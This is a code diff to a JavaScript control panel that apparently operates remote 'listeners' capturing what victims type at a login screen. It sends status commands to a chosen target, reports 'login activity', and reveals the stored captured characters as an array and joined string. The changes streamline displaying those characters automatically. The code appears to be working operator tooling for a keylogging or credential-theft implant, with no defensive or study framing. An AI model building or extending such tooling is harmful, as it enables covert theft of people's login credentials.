@@ -25,36 +25,16 @@
       };
 
       let selectedId = null;
-      let latestChars = [];          // holds the last lucyslaptazdom we received
+      let latestChars = [];
 
-      // UI elements
-      const target = make(
-        "div",
-        "lucy-control-target",
-        "No listener selected."
-      );
-
-      const activity = make(
-        "div",
-        "lucy-control-multiplier",
-        "Login activity: not checked"
-      );
-
-      const status = make(
-        "p",
-        "lucy-control-state",
-        "Waiting for listener status."
-      );
+      const target = make("div", "lucy-control-target", "No listener selected.");
+      const activity = make("div", "lucy-control-multiplier", "Login activity: not checked");
+      const status = make("p", "lucy-control-state", "Waiting for listener status.");
 
       const revealBtn = make("button", "lucy-control-button", "Reveal stored characters");
       revealBtn.type = "button";
-      revealBtn.disabled = true;
 
-      const revealed = make(
-        "pre",
-        "lucy-control-revealed",
-        "(nothing revealed yet)"
-      );
+      const revealed = make("pre", "lucy-control-revealed", "(nothing revealed yet)");
       revealed.style.whiteSpace = "pre-wrap";
       revealed.style.wordBreak = "break-all";
       revealed.style.marginTop = "8px";
@@ -66,18 +46,16 @@
       const note = make(
         "p",
         "lucy-control-note",
-        "Click Reveal to show the characters currently stored in lucyslaptazdom on the selected listener."
+        "Reveal shows the characters currently stored in lucyslaptazdom on the selected listener."
       );
 
       workspace.append(target, activity, status, revealBtn, revealed, note);
 
-      // ---------- helpers ----------
       function setRevealedText(chars) {
         if (!Array.isArray(chars) || chars.length === 0) {
           revealed.textContent = "(empty)";
           return;
         }
-        // Show both the raw array and a joined string for readability
         revealed.textContent =
           "Array (" + chars.length + "): " + JSON.stringify(chars) +
           "\n\nJoined: " + chars.join("");
@@ -85,13 +63,12 @@
 
       function queryStatus(peer) {
         selectedId = peer?.id || null;
-        latestChars = [];
-        revealBtn.disabled = true;
-        setRevealedText([]);
 
         target.textContent = peer
           ? "Target listener: " + (peer.label || peer.id) + " · ID " + peer.id
           : "No listener selected. Select one on Dashboard.";
+
+        revealBtn.disabled = !peer || !peer.online;
 
         if (!peer || !peer.online) {
           activity.textContent = "Login activity: unavailable";
@@ -107,36 +84,35 @@
         try {
           context.sendCommand("accountplay.status", {}, peer.id);
         } catch (error) {
-          status.textContent =
-            "Could not request status: " + (error.message || error);
+          status.textContent = "Could not request status: " + (error.message || error);
         }
       }
 
-      // ---------- events ----------
       revealBtn.addEventListener("click", () => {
         setRevealedText(latestChars);
+        const peer = context.getSelectedParticipant();
+        if (peer && peer.online) queryStatus(peer);
       });
 
       const offSelection = context.onSelectionChange(queryStatus);
 
-      const offResponse = context.onResponse(message => {
-        if (
-          message.command !== "accountplay.status" ||
-          String(message.from) !== String(selectedId)
-        ) {
-          return;
-        }
+      const offResponse = context.onResponse((message) => {
+        if (String(message.from) !== String(selectedId)) return;
+        if (message.command && message.command !== "accountplay.status") return;
 
-        if (message.status !== "ok" || !message.result) {
+        const result = message.result && typeof message.result === "object"
+          ? message.result
+          : message;
+
+        if (message.status && message.status !== "ok") {
           activity.textContent = "Login activity: unavailable";
-          status.textContent =
-            message.error?.message || message.status || "Request failed.";
-          latestChars = [];
-          revealBtn.disabled = true;
+          status.textContent = message.error?.message || message.status || "Request failed.";
           return;
         }
 
-        const result = message.result;
+        if (typeof result.inputActivity !== "boolean" && !Array.isArray(result.lucyslaptazdom)) {
+          return;
+        }
 
         activity.textContent = result.inputActivity
           ? "Login activity: observed"
@@ -146,15 +122,11 @@
           ? "The listener has seen the login screen."
           : "The listener has not seen the login screen yet.";
 
-        // Store the characters so the Reveal button can show them
-        latestChars = Array.isArray(result.lucyslaptazdom)
-          ? result.lucyslaptazdom
-          : [];
-
+        latestChars = Array.isArray(result.lucyslaptazdom) ? result.lucyslaptazdom : [];
         revealBtn.disabled = false;
+        setRevealedText(latestChars);
       });
 
-      // Initial load
       queryStatus(context.getSelectedParticipant());
 
       return () => {
